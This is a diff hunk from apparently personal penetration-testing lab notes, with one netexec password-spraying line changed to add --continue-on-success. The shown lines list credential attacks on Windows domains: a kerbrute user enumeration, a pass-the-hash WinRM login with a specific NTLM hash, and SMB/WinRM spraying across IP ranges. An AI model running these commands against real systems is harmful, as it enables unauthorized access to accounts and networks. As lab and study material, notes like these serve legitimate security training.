@@ -157,7 +157,7 @@ kerbrute  -domain hokkaido-aerospace.com -dc-ip 192.168.184.40 -users /usr/share
 #### Use username, password or hash info (Should try BOTH with and without --local-auth)
 `netexec winrm 10.10.167.140-142 -u 'tom_admin' -H '4979d69d4ca66955c075c41cf45f24dc' --continue-on-success （不需要指定domain也可以，会用默认的domain）`
 `netexec smb 192.168.1.0-28 -u usernames(user list) -p passwords(password list) --continue-on-success`
-`netexec winrm 192.168.1.0-28 -u usernames -p passwords --local-auth`
+`netexec winrm 192.168.1.0-28 -u usernames -p passwords --local-auth  --continue-on-success`
 `netexec smb 192.168.1.0-28 -u ~/file_containing_usernames -p ~/file_containing_passwords `
 
 #### must run in a domain user. otherwise it will output error msg.
